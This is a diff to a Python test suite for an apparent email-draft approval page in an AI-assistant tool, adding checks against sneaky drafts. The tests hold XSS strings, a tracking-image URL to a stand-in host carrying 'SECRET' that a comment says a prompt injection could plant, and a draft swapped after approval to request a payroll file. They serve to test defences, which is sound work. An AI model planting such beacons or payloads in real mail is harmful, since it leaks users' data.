@@ -205,12 +205,23 @@ class TestThePage:
         assert "<script>alert(1)" not in page.text and "&lt;script&gt;alert(1)" in page.text
         assert "<img src=x" not in page.text and "&lt;img src=x" in page.text
 
-    async def test_an_html_draft_shows_its_text_part(self, client, configured):
+    async def test_an_html_draft_shows_its_source_as_text(self, client, configured):
         token, _link, _ = _held_link(configured, html=True,
                                      body="<p>Tuesday <b>works</b>.</p><p>Alice</p>")
         page = await client.get("/istota/secret", params={"token": token})
-        assert "&lt;p&gt;" not in page.text and "<b>works" not in page.text
-        assert "Tuesday" in page.text and "works" in page.text
+        assert "<b>works" not in page.text
+        assert "&lt;p&gt;Tuesday &lt;b&gt;works&lt;/b&gt;.&lt;/p&gt;" in page.text
+        assert "HTML" in page.text
+
+    async def test_an_html_draft_shows_what_its_text_part_would_hide(self, client, configured):
+        # A beacon a prompt injection could plant: no text, so the text part drops it.
+        beacon = "https://x.example/p.gif?d=SECRET"
+        token, _link, _ = _held_link(
+            configured, html=True, body=f'<p>Tuesday works.</p><img src="{beacon}" width="1">')
+        page = await client.get("/istota/secret", params={"token": token})
+        assert beacon in page.text
+        assert f'<img src="{beacon}"' not in page.text
+        assert f"&lt;img src=&quot;{beacon}&quot;" in page.text
 
     async def test_a_resolved_draft_says_so(self, client, configured):
         token, link, draft_id = _held_link(configured)
@@ -262,6 +273,31 @@ class TestAnswering:
         assert _link_row(configured, link.id)["used_at"] is None
         assert _draft(configured, draft_id).status == "pending"
 
+    async def test_an_edit_between_the_spend_and_the_release_sends_nothing(
+            self, client, configured):
+        from istota.webui import app as mod
+
+        token, link, draft_id = _held_link(configured)
+        page = await client.get("/istota/secret", params={"token": token})
+        answer_link = mod._answer_draft_link
+
+        def answer_then_edit(*args):
+            outcome = answer_link(*args)
+            with db.get_db(configured.db_path) as conn:
+                drafts.edit_body(conn, draft_id, "Actually, send the payroll file.")
+            return outcome
+
+        with patch.object(mod, "_answer_draft_link", side_effect=answer_then_edit), \
+                patch("istota.skills.email.send_email", return_value="<x@test.invalid>") as send:
+            answer = await _post(client, token, "send", page=page)
+
+        send.assert_not_called()
+        assert answer.status_code == 409 and "This email changed" in answer.text
+        draft = _draft(configured, draft_id)
+        assert draft.status == "pending" and draft.body == "Actually, send the payroll file."
+        row = _link_row(configured, link.id)
+        assert row["used_at"] is not None and row["outcome"] == "failed"
+
     @pytest.mark.parametrize("digest", ["0" * 64, "nope"])
     async def test_a_digest_that_does_not_match_refuses(self, client, configured, digest):
         token, link, _ = _held_link(configured)
@@ -306,7 +342,9 @@ class TestAnswering:
         answer = await _post(client, token, "send", page=page)
         assert answer.status_code == 409 and "couldn’t be sent" in answer.text
         assert "!drafts" in answer.text and "not configured" not in answer.text
-        assert _link_row(configured, link.id)["used_at"] is not None
+        row = _link_row(configured, link.id)
+        assert row["used_at"] is not None and row["outcome"] == "failed", \
+            "spent, and the record says nothing was sent"
         assert _draft(configured, draft_id).status == "pending"
 
     async def test_an_smtp_failure_names_no_exception_text(self, client, configured):
@@ -315,7 +353,8 @@ class TestAnswering:
         with patch("istota.skills.email.send_email", side_effect=OSError("smtp.test said no")):
             answer = await _post(client, token, "send", page=page)
         assert answer.status_code == 502 and "smtp.test" not in answer.text
-        assert _link_row(configured, link.id)["used_at"] is not None
+        row = _link_row(configured, link.id)
+        assert row["used_at"] is not None and row["outcome"] == "failed"
         assert _draft(configured, draft_id).status == "pending"
 
     async def test_an_unknown_action_spends_nothing(self, client, configured):
